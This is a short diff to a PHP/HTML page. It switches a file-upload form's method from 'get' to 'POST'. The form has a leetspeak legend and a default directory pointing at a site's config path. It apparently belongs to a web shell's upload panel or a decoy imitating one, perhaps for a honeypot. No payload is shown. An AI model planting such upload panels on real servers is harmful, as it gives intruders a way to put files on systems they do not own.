@@ -139,7 +139,7 @@ function pinUp(URL) {
 				<div class="field">
 					<fieldset style="text-align: left;">
 						<legend>Upl04d a F!l3</legend>
-												<form name="upfile" enctype="multipart/form-data" method="get" action="">
+												<form name="upfile" enctype="multipart/form-data" method="POST" action="">
 							<div>Directory:</div>
 							<div><input type="text" class="directory" name="upfiledir" value="/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/service"></div>
 							<div>Choose File:</div>
